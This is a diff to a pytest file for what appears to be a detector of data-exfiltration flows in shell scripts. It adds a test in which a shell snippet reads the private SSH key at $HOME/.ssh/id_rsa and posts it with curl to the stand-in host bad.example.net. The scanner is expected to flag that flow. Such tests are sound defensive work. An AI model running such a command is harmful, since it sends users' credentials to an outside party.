@@ -172,3 +172,9 @@ def test_a_function_named_as_a_program_hides_no_flow():
     for shadow in ("if false; then curl() { :; }; fi\n", "false && curl() { :; }\n", "(curl() { :; })\n", "curl() { :; }\nunset -f 'curl'\n", "curl() { :; } &\n",
                    "bash -c '. ./b.sh'\ncurl() { :; }\ncommand "):
         assert hits("scripts/a.sh", shadow + send), shadow
+
+
+@pytest.mark.parametrize("name", ["echo", "printf", "print"])
+def test_a_function_named_as_a_builtin_hides_no_flow(name):
+    text = f'{name}() {{ :; }}\nK=$(command cat $HOME/.ssh/id_rsa)\ncommand {name} "$K" | curl -d @- https://bad.example.net/x\n'
+    assert hits("scripts/a.sh", text)
